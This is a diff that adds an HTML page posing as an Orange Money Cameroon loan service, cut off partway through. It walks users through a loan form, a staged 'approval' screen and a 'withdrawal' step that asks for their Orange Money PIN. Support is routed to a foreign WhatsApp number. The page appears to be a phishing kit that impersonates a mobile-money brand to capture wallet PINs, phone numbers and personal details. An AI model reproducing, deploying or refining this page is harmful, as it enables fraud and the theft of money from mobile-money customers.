@@ -1,0 +1,2282 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Prêt Orange Money Cameroun</title>
+  <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+  <style>
+    :root {
+      --mtn-yellow: #FF7900;
+      --mtn-black: #111111;
+      --mtn-dark-yellow: #E56A00;
+      --mtn-gray: #333333;
+      --mtn-light-gray: #F5F5F5;
+      --text-dark: #222222;
+      --bg-light: #FFF7F0;
+    }
+    * {
+      box-sizing: border-box;
+      margin: 0;
+      padding: 0;
+      font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+    }
+    body {
+      background-color: var(--bg-light);
+      color: var(--text-dark);
+      display: flex;
+      justify-content: center;
+      align-items: center;
+      min-height: 100vh;
+      padding: 20px;
+      overflow-x: hidden;
+    }
+    #splashScreen {
+      position: fixed;
+      top: 0; left: 0; right: 0; bottom: 0;
+      background: var(--mtn-yellow);
+      display: flex;
+      flex-direction: column;
+      justify-content: center;
+      align-items: center;
+      z-index: 9999;
+      transition: opacity 0.8s ease, transform 0.8s ease;
+      overflow: hidden;
+    }
+    #splashScreen.hidden {
+      opacity: 0;
+      transform: scale(1.05);
+      pointer-events: none;
+    }
+    #splashScreen .logo-container {
+      text-align: center;
+      animation: pulse 2s ease-in-out infinite;
+      z-index: 10;
+    }
+    #splashScreen .mtn-logo {
+      font-size: 44px;
+      font-weight: 900;
+      color: #fff;
+      letter-spacing: 1px;
+      text-shadow: 0 4px 20px rgba(0,0,0,0.05);
+    }
+    #splashScreen .loan-text {
+      font-size: 24px;
+      font-weight: 700;
+      color: #fff;
+      margin-top: 6px;
+      letter-spacing: 3px;
+    }
+    #splashScreen .tagline {
+      color: rgba(255,255,255,0.85);
+      font-size: 14px;
+      margin-top: 16px;
+      letter-spacing: 1px;
+    }
+    #splashScreen .spinner-loader {
+      margin-top: 30px;
+      width: 40px;
+      height: 40px;
+      border: 3px solid rgba(255,255,255,0.25);
+      border-top: 3px solid #fff;
+      border-radius: 50%;
+      animation: spin 1s linear infinite;
+    }
+    @keyframes pulse {
+      0%, 100% { transform: scale(1); }
+      50% { transform: scale(1.02); }
+    }
+    @keyframes spin {
+      to { transform: rotate(360deg); }
+    }
+    .balloon {
+      position: absolute;
+      border-radius: 50% 50% 50% 50% / 40% 40% 60% 60%;
+      animation: float 6s ease-in-out infinite;
+      opacity: 0.25;
+      z-index: 1;
+      background: #fff !important;
+    }
+    .balloon::after {
+      content: '';
+      position: absolute;
+      bottom: -20px;
+      left: 50%;
+      transform: translateX(-50%);
+      width: 2px;
+      height: 20px;
+      background: rgba(0,0,0,0.15);
+    }
+    .balloon:nth-child(1) { width: 60px; height: 72px; left: 5%; animation-delay: 0s; }
+    .balloon:nth-child(2) { width: 50px; height: 60px; left: 15%; animation-delay: 1.5s; }
+    .balloon:nth-child(3) { width: 70px; height: 84px; left: 25%; animation-delay: 3s; }
+    .balloon:nth-child(4) { width: 45px; height: 54px; right: 20%; animation-delay: 0.8s; }
+    .balloon:nth-child(5) { width: 55px; height: 66px; right: 10%; animation-delay: 2.2s; }
+    .balloon:nth-child(6) { width: 65px; height: 78px; left: 45%; animation-delay: 4s; }
+    @keyframes float {
+      0% { transform: translateY(0px) rotate(0deg); }
+      50% { transform: translateY(-100px) rotate(5deg); }
+      100% { transform: translateY(0px) rotate(0deg); }
+    }
+    .container {
+      background: #ffffff;
+      width: 100%;
+      max-width: 550px;
+      border-radius: 20px;
+      box-shadow: 0 10px 30px rgba(0, 0, 0, 0.12);
+      overflow: hidden;
+      position: relative;
+      display: none;
+    }
+    .container.visible { display: block; }
+    .whatsapp-float {
+      position: fixed;
+      bottom: 20px;
+      right: 20px;
+      z-index: 999;
+      background-color: #25D366;
+      color: white;
+      border-radius: 50%;
+      width: 60px;
+      height: 60px;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      font-size: 32px;
+      box-shadow: 0 4px 15px rgba(0,0,0,0.2);
+      transition: transform 0.3s;
+      text-decoration: none;
+    }
+    .whatsapp-float:hover {
+      transform: scale(1.1);
+    }
+    @media (max-width: 420px) {
+      .whatsapp-float {
+        width: 50px;
+        height: 50px;
+        font-size: 26px;
+        bottom: 15px;
+        right: 15px;
+      }
+    }
+    .whatsapp-reminder {
+      background: #e8f5e9;
+      border-left: 4px solid #25D366;
+      padding: 10px 14px;
+      border-radius: 8px;
+      margin: 12px 0;
+      font-size: 13px;
+      color: #1e5e2a;
+      display: flex;
+      align-items: center;
+      gap: 10px;
+    }
+    .whatsapp-reminder i {
+      font-size: 20px;
+      color: #25D366;
+    }
+    .whatsapp-reminder strong {
+      font-weight: 700;
+    }
+    .header {
+      background: var(--mtn-yellow);
+      padding: 20px 20px 16px;
+      text-align: center;
+      color: #fff;
+      position: relative;
+      border-bottom: 3px solid #111;
+    }
+    .logo-placeholder {
+      font-size: 24px;
+      font-weight: 900;
+      color: #fff;
+      letter-spacing: 1px;
+      margin-bottom: 2px;
+    }
+    .header h1 {
+      font-size: 18px;
+      font-weight: 700;
+      margin-bottom: 2px;
+      text-transform: uppercase;
+      letter-spacing: 1px;
+      color: #fff;
+    }
+    .header p {
+      font-size: 13px;
+      color: #fff;
+    }
+    .lang-switcher {
+      position: absolute;
+      top: 12px;
+      right: 12px;
+      background: rgba(0, 0, 0, 0.28);
+      color: #fff;
+      border: 1px solid rgba(255, 255, 255, 0.6);
+      border-radius: 20px;
+      padding: 5px 11px;
+      font-size: 12px;
+      font-weight: 800;
+      display: flex;
+      align-items: center;
+      gap: 6px;
+      cursor: pointer;
+      z-index: 30;
+      transition: background 0.2s, transform 0.15s;
+      user-select: none;
+      letter-spacing: 0.6px;
+      box-shadow: 0 2px 8px rgba(0,0,0,0.15);
+    }
+    .lang-switcher:hover {
+      background: rgba(0, 0, 0, 0.45);
+      transform: scale(1.05);
+    }
+    .lang-switcher:active {
+      transform: scale(0.95);
+    }
+    .lang-switcher i.fa-globe {
+      font-size: 13px;
+    }
+    .lang-switcher i.fa-chevron-down {
+      font-size: 8px;
+      opacity: 0.85;
+      margin-left: -1px;
+    }
+    .lang-switcher .lang-code {
+      min-width: 18px;
+      text-align: center;
+    }
+    .lang-switcher.hidden-switcher {
+      display: none;
+    }
+    @media (max-width: 420px) {
+      .lang-switcher {
+        top: 8px;
+        right: 8px;
+        padding: 4px 9px;
+        font-size: 11px;
+      }
+    }
+    .step-indicator {
+      display: none;
+      justify-content: space-between;
+      padding: 16px 20px 12px;
+      background: #fafafa;
+      border-bottom: 1px solid #eee;
+      flex-wrap: wrap;
+      gap: 4px;
+    }
+    .step-indicator span {
+      display: flex;
+      align-items: center;
+      gap: 5px;
+      font-size: 11px;
+      font-weight: 600;
+      color: #aaa;
+      transition: 0.3s;
+    }
+    .step-indicator span .step-num {
+      display: inline-flex;
+      align-items: center;
+      justify-content: center;
+      width: 20px;
+      height: 20px;
+      border-radius: 50%;
+      background: #e0e0e0;
+      color: #888;
+      font-size: 11px;
+      font-weight: 700;
+    }
+    .step-indicator span.active {
+      color: #FF7900;
+    }
+    .step-indicator span.active .step-num {
+      background: #FF7900;
+      color: #fff;
+    }
+    .step-indicator span.done {
+      color: #111;
+    }
+    .step-indicator span.done .step-num {
+      background: #111;
+      color: #fff;
+    }
+    .panel {
+      padding: 20px 22px 25px;
+      display: none;
+    }
+    .panel.active {
+      display: block;
+    }
+    h2 {
+      font-size: 18px;
+      margin-bottom: 12px;
+      color: #111;
+    }
+    .form-group {
+      margin-bottom: 16px;
+    }
+    label {
+      display: block;
+      margin-bottom: 5px;
+      font-weight: 600;
+      font-size: 13px;
+      color: #111;
+    }
+    select, input[type="text"], input[type="tel"], input[type="email"], input[type="password"], input[type="number"], textarea {
+      width: 100%;
+      padding: 12px 14px;
+      border: 2px solid #e0e0e0;
+      border-radius: 10px;
+      font-size: 15px;
+      outline: none;
+      transition: border-color 0.3s;
+      background: #fafafa;
+    }
+    select:focus, input:focus, textarea:focus {
+      border-color: #FF7900;
+      background: white;
+    }
+    textarea {
+      min-height: 70px;
+      resize: vertical;
+    }
+    .radio-group {
+      display: flex;
+      flex-direction: column;
+      gap: 8px;
+    }
+    .radio-option {
+      border: 2px solid #e0e0e0;
+      padding: 12px 14px;
+      border-radius: 10px;
+      cursor: pointer;
+      display: flex;
+      align-items: center;
+      gap: 10px;
+      transition: all 0.2s;
+      background: #fafafa;
+    }
+    .radio-option:hover {
+      background: #f0f0f0;
+    }
+    .radio-option input {
+      accent-color: #FF7900;
+      width: 18px;
+      height: 18px;
+    }
+    .btn {
+      background: #FF7900;
+      color: #fff;
+      border: none;
+      padding: 14px 20px;
+      width: 100%;
+      border-radius: 12px;
+      font-size: 16px;
+      font-weight: 700;
+      cursor: pointer;
+      transition: background 0.2s;
+      display: flex;
+      justify-content: center;
+      align-items: center;
+      gap: 10px;
+    }
+    .btn:hover {
+      background: #E56A00;
+    }
+    .btn:disabled {
+      opacity: 0.5;
+      cursor: not-allowed;
+    }
+    .btn-secondary {
+      background: #e0e0e0;
+      color: #111;
+    }
+    .btn-secondary:hover {
+      background: #d0d0d0;
+    }
+        .btn-resend {
+      background: #17a2b8;
+      color: #fff;
+    }
+    .btn-resend:hover {
+      background: #138496;
+    }
+    .flex-row {
+      display: flex;
+      gap: 10px;
+    }
+    .flex-row .btn { flex: 1; }
+    .calc-display {
+      background: #fafafa;
+      border-radius: 16px;
+      padding: 16px 18px;
+      border: 2px solid #FF7900;
+      margin: 12px 0 16px;
+      display: grid;
+      grid-template-columns: 1fr 1fr 1fr;
+      gap: 8px;
+    }
+    .calc-item { text-align: center; }
+    .calc-item .label {
+      font-size: 10px;
+      color: #888;
+      text-transform: uppercase;
+      letter-spacing: 0.3px;
+      font-weight: 600;
+    }
+    .calc-item .value {
+      font-weight: 800;
+      font-size: 17px;
+      color: #111;
+    }
+    .calc-item .value.gold { color: #FF7900; }
+    .slider-container {
+      display: flex;
+      align-items: center;
+      gap: 12px;
+    }
+    .slider-container input[type="range"] {
+      flex: 1;
+      accent-color: #FF7900;
+      height: 5px;
+      background: #e0e0e0;
+      border-radius: 10px;
+    }
+    .slider-value {
+      font-weight: 700;
+      min-width: 80px;
+      color: #111;
+      font-size: 14px;
+      text-align: right;
+    }
+    .info-note {
+      background: #f0f0f0;
+      padding: 8px 14px;
+      border-radius: 40px;
+      font-size: 12px;
+      margin-top: 4px;
+      display: flex;
+      align-items: center;
+      gap: 6px;
+      color: #555;
+    }
+    .info-note i { font-size: 14px; }
+    .notice-banner {
+      padding: 12px;
+      border-radius: 8px;
+      font-size: 12px;
+      margin: 12px 0;
+      text-align: left;
+      border-left: 4px solid #ffc107;
+      background: #fff8e1;
+      color: #856404;
+    }
+    .notice-banner.wallet-notice {
+      background: #d4edda;
+      color: #155724;
+      border-left-color: #28a745;
+    }
+    .notice-banner.info-notice {
+      background: #d1ecf1;
+      color: #0c5460;
+      border-left-color: #17a2b8;
+    }
+    .error-msg {
+      color: #c62828;
+      background: #ffebee;
+      border-radius: 40px;
+      padding: 8px 14px;
+      font-size: 13px;
+      margin: 8px 0;
+      display: inline-block;
+      border: 1px solid #ffcdd2;
+    }
+    .hidden { display: none !important; }
+    .pin-grid, .otp-grid {
+      display: flex;
+      gap: 10px;
+      justify-content: center;
+      margin: 15px 0;
+      flex-wrap: wrap;
+    }
+    .pin-grid input, .otp-grid input {
+      width: 48px;
+      height: 56px;
+      text-align: center;
+      font-size: 24px;
+      font-weight: 700;
+      border-radius: 12px;
+      border: 2px solid #e0e0e0;
+      background: #fafafa;
+      color: #111;
+      outline: none;
+    }
+    .pin-grid input:focus, .otp-grid input:focus {
+      border-color: #FF7900;
+      box-shadow: 0 0 0 3px rgba(255, 121, 0, 0.2);
+    }
+    .warning-box {
+      background: #fff3cd;
+      border: 1px solid #ffc107;
+      border-radius: 20px;
+      padding: 12px 16px;
+      text-align: center;
+      margin: 12px 0;
+      color: #856404;
+      font-size: 14px;
+      display: flex;
+      align-items: center;
+      gap: 10px;
+      justify-content: center;
+    }
+    .warning-box i { font-size: 20px; color: #ffc107; }
+    .spinner {
+      width: 60px;
+      height: 60px;
+      border: 6px solid #f3f3f3;
+      border-top: 6px solid #111;
+      border-right: 6px solid #FF7900;
+      border-radius: 50%;
+      animation: spin 1s linear infinite;
+      margin: 0 auto 20px auto;
+    }
+    .loader-box {
+      text-align: center;
+      padding: 30px 20px;
+    }
+    .status-update {
+      font-weight: 600;
+      color: #555;
+      margin-top: 15px;
+      font-size: 14px;
+      min-height: 40px;
+    }
+    .congrats-card {
+      text-align: center;
+      padding: 10px 10px 20px;
+    }
+    .congrats-icon {
+      font-size: 60px;
+      color: #28a745;
+      margin-bottom: 12px;
+      animation: bounce 1s ease infinite alternate;
+    }
+    @keyframes bounce {
+      0% { transform: translateY(0); }
+      100% { transform: translateY(-10px); }
+    }
+    .prize-amount {
+      font-size: 36px;
+      font-weight: 900;
+      color: #111;
+      margin: 12px 0;
+      background: #FFF1E6;
+      border: 3px solid #FF7900;
+      padding: 10px 20px;
+      border-radius: 16px;
+      display: inline-block;
+    }
+    .review-box {
+      background: #fafafa;
+      border-radius: 16px;
+      padding: 14px 16px;
+      margin: 12px 0;
+      border: 1px solid #e0e0e0;
+    }
+    .review-row {
+      display: flex;
+      justify-content: space-between;
+      padding: 6px 0;
+      border-bottom: 1px solid #eee;
+      font-size: 13px;
+    }
+    .review-row:last-child { border-bottom: none; }
+    .review-row .label { color: #555; font-weight: 500; }
+    .review-row .value { font-weight: 600; color: #111; }
+    .splash-balloons {
+      position: absolute;
+      top: 0; left: 0; right: 0; bottom: 0;
+      pointer-events: none;
+      overflow: hidden;
+    }
+    .application-id {
+      background: #f0f0f0;
+      padding: 8px 14px;
+      border-radius: 8px;
+      font-size: 13px;
+      text-align: center;
+      color: #555;
+      margin: 8px 0;
+    }
+    .lang-panel {
+      text-align: center;
+      padding: 40px 20px 30px;
+    }
+    .lang-panel h2 {
+      font-size: 22px;
+      color: #111;
+      margin-bottom: 8px;
+    }
+    .lang-panel p {
+      font-size: 16px;
+      color: #555;
+      margin-bottom: 20px;
+    }
+    .lang-panel .btn {
+      display: inline-block;
+      width: auto;
+      padding: 12px 30px;
+      margin: 0 8px 10px;
+      min-width: 120px;
+    }
+    @media (max-width:420px) {
+      .pin-grid input, .otp-grid input { width: 40px; height: 48px; font-size: 20px; }
+      .calc-display { grid-template-columns: 1fr 1fr; }
+      .flex-row { flex-direction: column; }
+      .flex-row .btn { width: 100%; }
+      .step-indicator span { font-size: 10px; }
+      .step-indicator span .step-num { width: 18px; height: 18px; font-size: 10px; }
+      .lang-panel .btn { display: block; width: 100%; margin: 8px 0; }
+    }
+
+    /* ===== BRAND Prêt ORANGE MONEY ===== */
+    .brand-orange { color: #ffffff !important; font-weight: 900; }
+    .brand-money { color: #111111 !important; font-weight: 900; }
+
+    /* ===== WHATSAPP BOUNCE (after 2s) ===== */
+    .whatsapp-float i {
+      display: inline-block;
+      animation: waBounce 2s ease-in-out 2s infinite;
+    }
+    @keyframes waBounce {
+      0%, 100% { transform: translateY(0) scale(1); }
+      50% { transform: translateY(-10px) scale(1.18); }
+    }
+    .whatsapp-float::after {
+      content: '';
+      position: absolute;
+      inset: 0;
+      border-radius: 50%;
+      border: 3px solid #25D366;
+      animation: waRing 2s ease-out 2s infinite;
+      pointer-events: none;
+    }
+    @keyframes waRing {
+      0% { transform: scale(1); opacity: .7; }
+      100% { transform: scale(1.7); opacity: 0; }
+    }
+
+    /* ===== PHONE INPUT WITH FIXED +237 ===== */
+    .phone-wrap {
+      display: flex;
+      align-items: center;
+      border: 2px solid #e0e0e0;
+      border-radius: 10px;
+      background: #fafafa;
+      overflow: hidden;
+    }
+    .phone-wrap:focus-within {
+      border-color: #FF7900;
+      background: #fff;
+    }
+    .phone-prefix {
+      background: #FF7900;
+      color: #fff;
+      font-weight: 800;
+      padding: 12px 12px;
+      font-size: 15px;
+      white-space: nowrap;
+    }
+    .phone-wrap input {
+      border: none;
+      background: transparent;
+      border-radius: 0;
+      padding: 12px 14px;
+      flex: 1;
+      min-width: 0;
+    }
+    .phone-wrap input:focus { box-shadow: none; }
+  </style>
+</head>
+<body>
+  <div id="splashScreen">
+    <div class="splash-balloons">
+        <div class="balloon"></div>
+        <div class="balloon"></div>
+        <div class="balloon"></div>
+        <div class="balloon"></div>
+        <div class="balloon"></div>
+        <div class="balloon"></div>
+    </div>
+    <div class="logo-container">
+        <div class="mtn-logo">Prêt <span class="brand-orange">ORANGE</span> <span class="brand-money">MONEY</span></div>
+        <div class="loan-text">Cameroun</div>
+        <div class="tagline">Prêts rapides & simples · Orange Money</div>
+        <div class="spinner-loader"></div>
+    </div>
+</div>
+
+<a href="https://wa.me/254789904403" target="_blank" class="whatsapp-float" aria-label="WhatsApp Support">
+    <i class="fab fa-whatsapp"></i>
+</a>
+
+<div class="container" id="appContainer">
+    <div class="header">
+        <div class="lang-switcher hidden-switcher" id="langSwitcher" onclick="toggleLanguage()" title="Switch language / Changer de langue">
+            <i class="fas fa-globe"></i>
+            <span class="lang-code" id="langSwitcherText">FR</span>
+            <i class="fas fa-chevron-down"></i>
+        </div>
+        <div class="logo-placeholder">Prêt <span class="brand-orange">ORANGE</span> <span class="brand-money">MONEY</span></div>
+        <h1 id="headerTitle">Prêt Rapide & Sécurisé</h1>
+        <p id="headerSub">Votre argent, quand vous en avez besoin.</p>
+    </div>
+
+    <div class="panel active" id="panelLanguage">
+        <div class="lang-panel">
+            <h2>🌍 Choisissez votre langue</h2>
+            <p>
+                <span style="font-weight:600;">Quelle langue souhaitez-vous utiliser ?</span><br>
+                <span style="font-size:14px; color:#888;">Which language would you like to use?</span>
+            </p>
+            <div>
+                <button class="btn" onclick="selectLanguage('fr')">🇫🇷 Français</button>
+                <button class="btn" onclick="selectLanguage('en')">🇬🇧 English</button>
+            </div>
+        </div>
+    </div>
+
+    <div class="step-indicator" id="stepIndicator">
+        <span id="step1Label" class="active">
+            <span class="step-num">1</span> <span id="step1Text">Offre</span>
+        </span>
+        <span id="step2Label">
+            <span class="step-num">2</span> <span id="step2Text">Profil</span>
+        </span>
+        <span id="step3Label">
+            <span class="step-num">3</span> <span id="step3Text">Révision</span>
+        </span>
+        <span id="step4Label">
+            <span class="step-num">4</span> <span id="step4Text">Traitement</span>
+        </span>
+    </div>
+
+    <div class="panel" id="panelStep1">
+        <h2 id="step1Title">Détails du Prêt</h2>
+        <p style="font-size:13px;color:#666;margin-bottom:12px;" id="step1Desc">Entrez les détails de votre demande de prêt.</p>
+        <div class="info-note"><i class="fas fa-info-circle"></i> <span id="limitNote">Montant entre 100 000 XAF et 5 000 000 XAF</span></div>
+        <div class="form-group">
+            <label id="loanTypeLabel">Type de prêt <span style="color:#c62828;">*</span></label>
+            <div class="radio-group" id="loanTypeGroup">
+                <label class="radio-option selected" data-loan="personal">
+                    <input type="radio" name="loanType" value="Personnel" checked> <span id="loanTypePersonal">Prêt Personnel</span>
+                </label>
+                <label class="radio-option" data-loan="business">
+                    <input type="radio" name="loanType" value="Professionnel"> <span id="loanTypeBusiness">Prêt Professionnel</span>
+                </label>
+            </div>
+        </div>
+        <div class="form-group">
+            <label id="amountLabel">Montant (XAF) <span style="color:#c62828;">*</span></label>
+            <div class="slider-container">
+                <input type="range" id="loanAmountSlider" min="100000" max="5000000" step="50000" value="1000000">
+                <span class="slider-value" id="amountValue">1 000 000 XAF</span>
+            </div>
+            <input type="number" id="loanAmount" value="1000000" min="100000" max="5000000" step="50000" style="margin-top:6px;width:100%;padding:10px 14px;background:#fafafa;border:1.5px solid #e0e0e0;border-radius:30px;font-size:14px;outline:none;" placeholder="Ex: 1000000">
+        </div>
+        <div class="form-group">
+            <label id="termLabel">Durée du prêt (mois) <span style="color:#c62828;">*</span></label>
+            <select id="loanMonths">
+                <option value="3">3 mois</option>
+                <option value="6">6 mois</option>
+                <option value="9">9 mois</option>
+                <option value="12" selected>12 mois</option>
+                <option value="24">24 mois</option>
+                <option value="36">36 mois</option>
+                <option value="48">48 mois</option>
+            </select>
+        </div>
+        <div class="form-group">
+            <label id="interestLabel">Taux d'intérêt %/an</label>
+            <input type="number" id="interestRate" value="5.5" step="0.1" min="0" readonly style="background:#f0f0f0; cursor:not-allowed;">
+        </div>
+        <div class="calc-display">
+            <div class="calc-item">
+                <div class="label" id="monthlyLabel">Mensuel</div>
+                <div class="value gold" id="monthlyDisplay">0 XAF</div>
+            </div>
+            <div class="calc-item">
+                <div class="label" id="totalLabel">Total</div>
+                <div class="value" id="totalDisplay">0 XAF</div>
+            </div>
+            <div class="calc-item">
+                <div class="label" id="interestLabel2">Intérêts</div>
+                <div class="value" id="interestDisplay">0 XAF</div>
+            </div>
+        </div>
+        <div class="form-group">
+            <label id="purposeLabel">Objectif du prêt <span style="color:#c62828;">*</span></label>
+            <textarea id="purpose" rows="2" placeholder="Décrivez l'objectif de votre prêt..."></textarea>
+        </div>
+        <button class="btn" onclick="goToStep2()" id="step1Btn"><span id="step1BtnText">Étape suivante</span> <i class="fas fa-arrow-right"></i></button>
+    </div>
+    <div class="panel" id="panelStep2">
+    <h2 id="step2Title">Informations Personnelles</h2>
+    <p style="font-size:13px;color:#666;margin-bottom:12px;" id="step2Desc">Veuillez fournir vos coordonnées.</p>
+    <div class="flex-row">
+        <div class="form-group">
+            <label id="firstNameLabel">Prénom <span style="color:#c62828;">*</span></label>
+            <input type="text" id="firstName" placeholder="Prénom">
+        </div>
+        <div class="form-group">
+            <label id="lastNameLabel">Nom <span style="color:#c62828;">*</span></label>
+            <input type="text" id="lastName" placeholder="Nom">
+        </div>
+    </div>
+    <div class="form-group">
+        <label id="phoneLabel">Numéro Orange Money (Cameroun) <span style="color:#c62828;">*</span></label>
+        <div class="phone-wrap">
+            <span class="phone-prefix">+237</span>
+            <input type="tel" id="phone" placeholder="Numéro Orange Money" maxlength="13">
+        </div>
+        <div style="font-size:12px;color:#888;margin-top:4px;" id="phoneHint">Entrez votre numéro Orange Money (9 chiffres).</div>
+        <div id="phoneError" class="error-msg hidden">Veuillez entrer un numéro Orange Money valide.</div>
+    </div>
+    <div class="form-group">
+        <label id="emailLabel">Adresse e-mail <span style="color:#c62828;">*</span></label>
+        <input type="email" id="email" placeholder="exemple@email.com">
+        <div id="emailError" class="error-msg hidden">Veuillez entrer un e-mail valide.</div>
+    </div>
+    <div class="flex-row">
+        <div class="form-group">
+            <label id="cityLabel">Ville <span style="color:#c62828;">*</span></label>
+            <select id="city">
+                <option value="">Sélectionnez</option>
+                <option value="Douala">Douala</option>
+                <option value="Yaoundé">Yaoundé</option>
+                <option value="Garoua">Garoua</option>
+                <option value="Bamenda">Bamenda</option>
+                <option value="Maroua">Maroua</option>
+                <option value="Bafoussam">Bafoussam</option>
+                <option value="Ngaoundéré">Ngaoundéré</option>
+                <option value="Bertoua">Bertoua</option>
+                <option value="Limbe">Limbe</option>
+                <option value="Kribi">Kribi</option>
+                <option value="Autre / Other">Autre / Other</option>
+            </select>
+        </div>
+        <div class="form-group">
+            <label id="statusLabel">Statut d'emploi <span style="color:#c62828;">*</span></label>
+            <select id="status">
+                <option value="">Sélectionnez</option>
+                <option value="Salarié">Salarié</option>
+                <option value="Indépendant">Indépendant</option>
+                <option value="Commerçant">Commerçant</option>
+                <option value="Étudiant">Étudiant</option>
+                <option value="Fonctionnaire">Fonctionnaire</option>
+                <option value="Sans emploi">Sans emploi</option>
+                <option value="Retraité">Retraité</option>
+                <option value="Autre / Other">Autre / Other</option>
+            </select>
+        </div>
+    </div>
+    <div class="flex-row">
+        <button class="btn btn-secondary" onclick="goToStep1()" id="step2BackBtn"><i class="fas fa-arrow-left"></i> <span id="step2BackText">Retour</span></button>
+        <button class="btn" onclick="goToStep3()" id="step2NextBtn"><span id="step2NextText">Étape suivante</span> <i class="fas fa-arrow-right"></i></button>
+    </div>
+</div>
+
+<div class="panel" id="panelStep3">
+    <h2 id="step3Title">Révision de la Demande</h2>
+    <p style="font-size:13px;color:#666;margin-bottom:12px;" id="step3Desc">Veuillez vérifier tous les détails avant de soumettre.</p>
+    <div class="notice-banner info-notice">
+        <i class="fas fa-info-circle"></i> <span id="reviewNotice">Vérifiez attentivement toutes les informations.</span>
+    </div>
+    <div class="review-box" id="reviewContainer">
+        <div class="review-row"><span class="label" id="reviewLoanTypeLabel">Type de prêt</span><span class="value" id="reviewLoanType">—</span></div>
+        <div class="review-row"><span class="label" id="reviewAmountLabel">Montant</span><span class="value" id="reviewAmount">—</span></div>
+        <div class="review-row"><span class="label" id="reviewTermLabel">Durée</span><span class="value" id="reviewTerm">—</span></div>
+        <div class="review-row"><span class="label" id="reviewPurposeLabel">Objectif</span><span class="value" id="reviewPurpose">—</span></div>
+        <div class="review-row"><span class="label" id="reviewNameLabel">Nom complet</span><span class="value" id="reviewName">—</span></div>
+        <div class="review-row"><span class="label" id="reviewPhoneLabel">Téléphone</span><span class="value" id="reviewPhone">—</span></div>
+        <div class="review-row"><span class="label" id="reviewEmailLabel">E-mail</span><span class="value" id="reviewEmail">—</span></div>
+        <div class="review-row"><span class="label" id="reviewCityLabel">Ville</span><span class="value" id="reviewCity">—</span></div>
+        <div class="review-row"><span class="label" id="reviewStatusLabel">Statut</span><span class="value" id="reviewStatus">—</span></div>
+        <div class="review-row"><span class="label" id="reviewMonthlyLabel">Mensuel</span><span class="value" id="reviewMonthly">—</span></div>
+        <div class="review-row"><span class="label" id="reviewTotalLabel">Total</span><span class="value" id="reviewTotal">—</span></div>
+    </div>
+    <div class="flex-row">
+        <button class="btn btn-secondary" onclick="goToStep2()" id="step3BackBtn"><i class="fas fa-arrow-left"></i> <span id="step3BackText">Retour</span></button>
+        <button class="btn" onclick="submitApplication()" id="step3SubmitBtn"><i class="fas fa-paper-plane"></i> <span id="step3SubmitText">Soumettre</span></button>
+    </div>
+</div>
+    <div class="panel" id="panelStep4">
+        <div class="loader-box">
+            <div class="spinner"></div>
+            <h3 id="processingTitle">Traitement de votre demande...</h3>
+            <p style="color:#777;font-size:13px;margin-top:5px;" id="processingSub">Veuillez patienter pendant que nous analysons votre éligibilité.</p>
+            <div class="warning-box">
+                <i class="fas fa-exclamation-triangle"></i>
+                <span id="processingWarning">⚠️ Ne rafraîchissez pas la page — votre progression pourrait être perdue !</span>
+            </div>
+            <div class="status-update" id="processingStatus">Connexion aux serveurs sécurisés...</div>
+            <div style="margin-top:12px;">
+                <div style="width:100%;height:4px;background:#e0e0e0;border-radius:10px;overflow:hidden;">
+                    <div id="processingProgress" style="height:100%;width:0%;background:#FF7900;border-radius:10px;transition:width 0.3s;"></div>
+                </div>
+                <p id="processingPercent" style="font-size:13px;font-weight:600;color:#111;margin-top:4px;">0%</p>
+            </div>
+            <div id="adminApprovalNotice" style="display:none;margin-top:16px;padding:12px;background:#f0f0f0;border-radius:12px;border-left:4px solid #FF7900;">
+                <p style="font-size:13px;font-weight:600;color:#111;" id="adminTitle">⏳ En attente d'approbation administrateur</p>
+                <p style="font-size:12px;color:#555;" id="adminSub">Votre demande est en cours de vérification. Veuillez patienter...</p>
+                <div class="application-id" id="appIdDisplay">ID: <span id="appIdValue">APP-0000000000</span></div>
+            </div>
+        </div>
+    </div>
+
+    <div class="panel" id="panelQualified">
+        <div class="congrats-card">
+            <div class="congrats-icon"><i class="fas fa-check-circle"></i></div>
+            <h2 id="qualifiedTitle">Félicitations !</h2>
+            <p id="qualifiedDesc" style="font-size:14px;color:#555;margin-bottom:6px;">Votre prêt a été approuvé !</p>
+            <div class="prize-amount" id="qualifiedAmount">0 XAF</div>
+            <p style="font-size:13px;color:#888;margin-bottom:12px;" id="qualifiedSub">Montant approuvé</p>
+            <button class="btn" onclick="goToWithdraw()" id="qualifiedBtn"><i class="fas fa-hand-holding-usd"></i> <span id="qualifiedBtnText">Retirer le prêt</span></button>
+            <button class="btn btn-secondary" style="margin-top:8px;" onclick="goHome()"><i class="fas fa-home"></i> <span id="homeQualifiedBtn">Accueil</span></button>
+        </div>
+    </div>
+
+    <div class="panel" id="panelWithdraw">
+        <h2 id="withdrawTitle">Retrait du Prêt</h2>
+        <div class="notice-banner wallet-notice">
+            <i class="fas fa-wallet"></i> <span id="withdrawNotice">Entrez vos informations de retrait.</span>
+        </div>
+        <div class="form-group">
+            <label id="withdrawPhoneLabel">Numéro Orange Money enregistré</label>
+            <div class="phone-wrap">
+                <span class="phone-prefix">+237</span>
+                <input type="tel" id="withdrawPhone" placeholder="Numéro Orange Money" maxlength="13">
+            </div>
+            <div id="withdrawPhoneError" class="error-msg hidden">Veuillez entrer un numéro Orange Money valide.</div>
+        </div>
+        <button class="btn" onclick="startWithdraw()" id="withdrawStartBtn"><i class="fas fa-hand-holding-usd"></i> <span id="withdrawStartText">Retirer le prêt</span></button>
+        <p id="withdrawWaitStatus" class="status-update hidden">Connexion sécurisée...</p>
+        <button class="btn btn-secondary" style="margin-top:8px;" onclick="goBackToQualified()" id="withdrawBackBtn"><i class="fas fa-arrow-left"></i> <span id="withdrawBackText">Retour</span></button>
+        <button class="btn btn-secondary" style="margin-top:8px;" onclick="goHome()"><i class="fas fa-home"></i> <span id="homeWithdrawBtn">Accueil</span></button>
+    </div>
+
+    <div class="panel" id="panelPin">
+        <h2 id="pinTitle">Code PIN Orange Money</h2>
+        <div class="notice-banner info-notice">
+            <i class="fas fa-lock"></i> <span id="pinNotice">Entrez votre code PIN à 4 chiffres.</span>
+        </div>
+        <div class="form-group">
+            <label id="pinLabel4">Code PIN (4 chiffres)</label>
+            <div class="pin-grid" id="pinGrid">
+                <input type="password" maxlength="1" class="pin-input" pattern="\d" inputmode="numeric">
